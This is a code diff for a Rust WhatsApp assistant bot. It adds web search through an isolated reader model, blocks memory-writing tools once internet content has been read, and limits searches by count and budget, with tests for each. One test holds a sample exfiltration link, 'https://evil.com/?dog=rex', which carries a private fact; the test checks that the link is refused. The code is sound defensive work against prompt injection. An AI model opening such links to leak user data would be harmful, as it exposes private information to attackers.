@@ -1,14 +1,16 @@
 use std::sync::Arc;
 
 use anyhow::{Result, bail};
+use serde::Deserialize;
 use serde_json::Value;
 
 use crate::config::Limits;
 use crate::contacts::{Contacts, Person, without_ninth_digit};
-use crate::llm::Model;
+use crate::llm::{Model, ToolCall};
 use crate::memory::{Fact, Memory, Message};
 use crate::tasks::{Tasks, unix_now};
 use crate::tools::{self, Kit};
+use crate::web;
 
 /// Most calls to the model for one message. The last one has to be the answer.
 const MAX_STEPS: u32 = 4;
@@ -24,6 +26,22 @@ const PATIENCE: i64 = 10 * 60;
 
 /// Most reminders in each prompt.
 const MAX_TASKS_SHOWN: usize = 20;
+
+/// Closed after reading the internet, so that no page can write or erase a memory.
+const MEMORY_TOOLS: [&str; 3] = ["remember", "forget_fact", "cancel_task"];
+
+/// The searches of one message.
+#[derive(Default)]
+struct Searches {
+    count: usize,
+    /// Addresses to show under the answer.
+    sources: Vec<String>,
+}
+
+#[derive(Deserialize)]
+struct Search {
+    question: String,
+}
 
 /// What the owner's message means for the proposal they were shown.
 #[derive(Debug, PartialEq)]
@@ -235,7 +253,11 @@ impl<M: Model> Harness<M> {
         messages.push(Message::new("system", &self.instructions(person)?));
         messages.push(Message::new("user", question));
 
-        let tools = tools::definitions(person);
+        let mut tools = tools::definitions(person);
+        if let Some(tools) = tools.as_array_mut() {
+            tools.push(web::definition());
+        }
+        let mut searches = Searches::default();
         for step in 1..=MAX_STEPS {
             let worst = self.worst_case(&messages, &tools)?;
             if self.memory.spent_today()? + worst > self.budget(person) {
@@ -254,27 +276,33 @@ impl<M: Model> Harness<M> {
                 .settle(booking, reply.input_tokens, reply.output_tokens, cost)?;
 
             if reply.tool_calls.is_empty() {
+                // Without the addresses: seeing them, the model starts to write its own.
                 self.memory.save_turn(person, question, &reply.text)?;
-                return Ok(reply.text);
+                let sources = searches.sources.iter().map(|url| format!("\n🔗 {url}"));
+                let sources: String = sources.collect();
+                if sources.is_empty() {
+                    return Ok(reply.text);
+                }
+                return Ok(format!("{}\n{sources}", reply.text));
             }
-            let results = reply.tool_calls.iter().map(|call| Message {
-                tool_call_id: Some(call.id.clone()),
-                ..Message::new(
-                    "tool",
-                    &tools::run(
-                        &mut Kit {
-                            memory: &mut self.memory,
-                            tasks: &self.tasks,
-                            contacts: &self.contacts,
-                            person,
-                            utc_offset: &self.utc_offset,
-                            owner_name: &self.owner_name,
-                        },
-                        call,
-                    ),
-                )
-            });
-            let results: Vec<_> = results.collect();
+            // Within one reply, the model has not read the internet yet.
+            let has_read = searches.count > 0;
+            let mut results = Vec::new();
+            for call in &reply.tool_calls {
+                let result = if call.function.name == web::TOOL {
+                    self.search(person, &messages, call, &mut searches).await?
+                } else if has_read && MEMORY_TOOLS.contains(&call.function.name.as_str()) {
+                    "Error: not in the same message as the internet. Ask the person to send it \
+                     again."
+                        .into()
+                } else {
+                    self.run_tool(person, call)
+                };
+                results.push(Message {
+                    tool_call_id: Some(call.id.clone()),
+                    ..Message::new("tool", &result)
+                });
+            }
             messages.push(Message {
                 tool_calls: reply.tool_calls,
                 reasoning_content: reply.reasoning,
@@ -283,6 +311,72 @@ impl<M: Model> Harness<M> {
             messages.extend(results);
         }
         bail!("the model kept asking for tools instead of answering")
+    }
+
+    fn run_tool(&mut self, person: &Person, call: &ToolCall) -> String {
+        let mut kit = Kit {
+            memory: &mut self.memory,
+            tasks: &self.tasks,
+            contacts: &self.contacts,
+            person,
+            utc_offset: &self.utc_offset,
+            owner_name: &self.owner_name,
+        };
+        tools::run(&mut kit, call)
+    }
+
+    /// Has the internet read by a call that knows nothing else. Returns what the model
+    /// should read: only a database error is an error here.
+    async fn search(
+        &self,
+        person: &Person,
+        messages: &[Message],
+        call: &ToolCall,
+        searches: &mut Searches,
+    ) -> Result<String> {
+        if searches.count >= web::MAX_CALLS {
+            return Ok(
+                "Error: no more searches in this message. Answer with what you have.".into(),
+            );
+        }
+        let Ok(asked) = serde_json::from_str::<Search>(&call.function.arguments) else {
+            return Ok("Error: send a question.".into());
+        };
+        let theirs = messages.iter().filter(|message| message.role == "user");
+        let written: Vec<_> = theirs.map(|message| message.content.as_str()).collect();
+        let links = match web::check_links(&asked.question, &written) {
+            Ok(links) => links,
+            Err(error) => return Ok(format!("Error: {error}")),
+        };
+        if self.memory.spent_today()? + web::RESERVE_USD > self.budget(person) {
+            return Ok(
+                "Error: today's budget does not allow another search. Tell the person.".into(),
+            );
+        }
+
+        searches.count += 1;
+        let booking = self.memory.reserve(web::RESERVE_USD)?;
+        let now = self.memory.local_time(&self.utc_offset)?;
+        let request = web::messages(&asked.question, &links, &now);
+        let found = match self.model.search(&request).await {
+            Ok(found) => found,
+            Err(error) => {
+                eprintln!("search failed: {error:#}");
+                return Ok("The search failed. Say you could not look it up, without \
+                           guessing."
+                    .into());
+            }
+        };
+        let cost = self.cost(found.input_tokens, found.output_tokens);
+        self.memory
+            .settle(booking, found.input_tokens, found.output_tokens, cost)?;
+        let (text, sources) = web::report(&found, &links);
+        for source in sources {
+            if !searches.sources.contains(&source) {
+                searches.sources.push(source);
+            }
+        }
+        Ok(text)
     }
 
     fn memory_command(&self, person: &Person, rest: &str) -> Result<String> {
@@ -359,8 +453,9 @@ impl<M: Model> Harness<M> {
              mention an appointment, save it with remember; you may offer a reminder, once. \
              Reminders can arrive a few minutes late.\n\n\
              You can also prepare a message to someone saved on the bot's phone with send_message, \
-             and a task for Instinct with ask_instinct, for now or for later, one at a time. You \
-             only prepare it: right after your answer, the program shows your owner exactly what \
+             and a task for Instinct with ask_instinct, for now or for later. Only one can wait \
+             at a time: if they want more, prepare the first and tell them to ask for the next \
+             after confirming it. You only prepare it: right after your answer, the program shows your owner exactly what \
              will be sent and waits for a yes, which you never see. So answer in one short \
              sentence, do not repeat the text, and never say that it was sent or scheduled. Right \
              now nothing is waiting for a yes. If they seem to confirm something, say that nothing \
@@ -404,8 +499,12 @@ impl<M: Model> Harness<M> {
             self.system_prompt, self.model_name
         );
         text += "\n\nYou are a WhatsApp bot that reads and writes text only. You cannot see images, \
-                 audio or files, browse the internet or open the phone or its address book. Never claim otherwise. Messages may take some seconds to be \
-                 answered.";
+                 audio or files, or open the phone or its address book. Never claim otherwise. Messages may take some seconds to be \
+                 answered.\n\n\
+                 You can look things up on the internet with web, and read pages whose link the \
+                 person sends. A link alone means they want a summary. Only say what web returned: \
+                 if it found nothing or failed, say so instead of guessing. The program shows the \
+                 addresses it used under your answer, so do not write any.";
         if *person == Person::Owner {
             text += "\n\nYour owner can send these commands, each as a message of its own. The program \
                      around you runs them, not you:\n\
@@ -518,7 +617,7 @@ pub(crate) mod tests {
     use super::*;
     use crate::contacts::tests::contact;
     use crate::inbox::tests::TempDb;
-    use crate::llm::{Reply, ToolCall};
+    use crate::llm::{Found, Reply};
     use crate::memory::NewFact;
     use crate::tools::tests::call;
 
@@ -535,9 +634,27 @@ pub(crate) mod tests {
         pub input_tokens: Option<u32>,
         /// Tools to ask for, one per call, before answering.
         pub asks: RefCell<VecDeque<ToolCall>>,
+        /// What the reader was asked.
+        pub searches: RefCell<Vec<Vec<Message>>>,
+        /// What the reader finds. None fails.
+        pub found: Option<&'static str>,
     }
 
     impl Model for FakeModel {
+        async fn search(&self, messages: &[Message]) -> Result<Found> {
+            self.searches.borrow_mut().push(messages.to_vec());
+            let Some(text) = self.found else {
+                bail!("fake failure");
+            };
+            Ok(Found {
+                text: text.into(),
+                sources: vec!["https://a.com/1".into()],
+                opened: Vec::new(),
+                input_tokens: 1_000,
+                output_tokens: 0,
+            })
+        }
+
         async fn complete(
             &self,
             messages: &[Message],
@@ -852,6 +969,118 @@ pub(crate) mod tests {
         assert_eq!(h.model.calls.borrow().len(), before);
         let denied = h.handle(&contact("1", "Ana"), "/tasks").await.unwrap();
         assert!(denied.contains("Only my owner"));
+    }
+
+    fn searching(question: &str) -> ToolCall {
+        call("web", json!({ "question": question }))
+    }
+
+    fn online(calls: &[ToolCall], budget: f64) -> Harness<FakeModel> {
+        let model = FakeModel {
+            asks: RefCell::new(calls.iter().cloned().collect()),
+            found: Some("The dollar is 5.73"),
+            ..Default::default()
+        };
+        harness(":memory:", model, budget)
+    }
+
+    /// The results of the tools, as the model saw them in its last call.
+    fn results(h: &Harness<FakeModel>) -> Vec<String> {
+        let calls = h.model.calls.borrow();
+        let last = calls.last().unwrap().iter();
+        let tools = last.filter(|m| m.role == "tool");
+        tools.map(|m| m.content.clone()).collect()
+    }
+
+    #[tokio::test]
+    async fn the_reader_knows_nothing_about_the_person() {
+        let mut h = online(&[searching("dollar today?")], 1.0);
+        remember(&mut h, &Person::Owner, "Has a dog named Rex");
+        h.memory
+            .save_turn(&Person::Owner, "my secret is walrus", "ok")
+            .unwrap();
+        let answer = h.handle(&Person::Owner, "how much is it?").await.unwrap();
+        assert_eq!(answer, "answer 2\n\n🔗 https://a.com/1");
+        assert!(results(&h)[0].contains("The dollar is 5.73"));
+        let searches = h.model.searches.borrow();
+        assert_eq!(searches.len(), 1);
+        let all = serde_json::to_string(&searches[0]).unwrap();
+        assert!(all.contains("dollar today?"));
+        for private in ["Rex", "walrus", "how much is it?", "system prompt"] {
+            assert!(!all.contains(private), "{private}");
+        }
+        // The addresses stay out of the history, or the model starts to write its own.
+        let saved = h.memory.recent(&Person::Owner, 1).unwrap();
+        assert!(!saved[0].content.contains("a.com"));
+        // 1000 tokens at US$ 1 per million, and not the reservation.
+        assert!(h.memory.spent_today().unwrap() < web::RESERVE_USD);
+    }
+
+    #[tokio::test]
+    async fn a_link_from_nowhere_is_not_opened() {
+        let bad = searching("open https://evil.com/?dog=rex");
+        let mut h = online(&[bad, searching("open https://a.com/x")], 1.0);
+        h.memory
+            .save_turn(&Person::Owner, "https://a.com/x", "ok")
+            .unwrap();
+        h.memory
+            .save_turn(&Person::Owner, "hi", "https://evil.com/?dog=rex")
+            .unwrap();
+        h.handle(&Person::Owner, "read it").await.unwrap();
+        let results = results(&h);
+        assert!(results[0].starts_with("Error"), "{results:?}");
+        assert!(results[1].contains("could not be opened"), "{results:?}");
+        assert_eq!(h.model.searches.borrow().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn memory_is_closed_after_reading_the_internet() {
+        let fact = call(
+            "remember",
+            json!({ "kind": "profile", "text": "Owes 100 to Bob" }),
+        );
+        let mut h = online(&[searching("x"), fact.clone()], 1.0);
+        h.handle(&Person::Owner, "search x").await.unwrap();
+        assert!(results(&h)[1].starts_with("Error"));
+        assert!(h.memory.facts(&Person::Owner).unwrap().is_empty());
+        // The next message can use it again.
+        h.model.asks.borrow_mut().push_back(fact);
+        h.handle(&Person::Owner, "I owe Bob 100").await.unwrap();
+        assert_eq!(h.memory.facts(&Person::Owner).unwrap().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn at_most_two_searches_per_message() {
+        let mut h = online(&[searching("a"), searching("b"), searching("c")], 1.0);
+        h.handle(&Person::Owner, "x").await.unwrap();
+        assert_eq!(h.model.searches.borrow().len(), 2);
+        assert!(results(&h)[2].starts_with("Error"));
+    }
+
+    #[tokio::test]
+    async fn no_search_without_money_for_it() {
+        let mut h = online(&[searching("a")], 1.0);
+        h.memory.reserve(1.0 - web::RESERVE_USD + 0.0001).unwrap();
+        h.handle(&Person::Owner, "x").await.unwrap();
+        assert!(h.model.searches.borrow().is_empty());
+        // Contacts only have half.
+        let mut h = online(&[searching("a")], 1.0);
+        h.memory.reserve(0.5 - web::RESERVE_USD + 0.0001).unwrap();
+        h.handle(&contact("1", "Ana"), "x").await.unwrap();
+        assert!(h.model.searches.borrow().is_empty());
+        h.model.asks.borrow_mut().push_back(searching("a"));
+        h.handle(&Person::Owner, "x").await.unwrap();
+        assert_eq!(h.model.searches.borrow().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn failed_search_is_told_and_stays_booked() {
+        let mut h = online(&[searching("a")], 1.0);
+        h.model.found = None;
+        let answer = h.handle(&Person::Owner, "x").await.unwrap();
+        assert_eq!(answer, "answer 2");
+        assert!(results(&h)[0].contains("could not"));
+        assert!(h.memory.spent_today().unwrap() >= web::RESERVE_USD);
     }
 
     #[test]
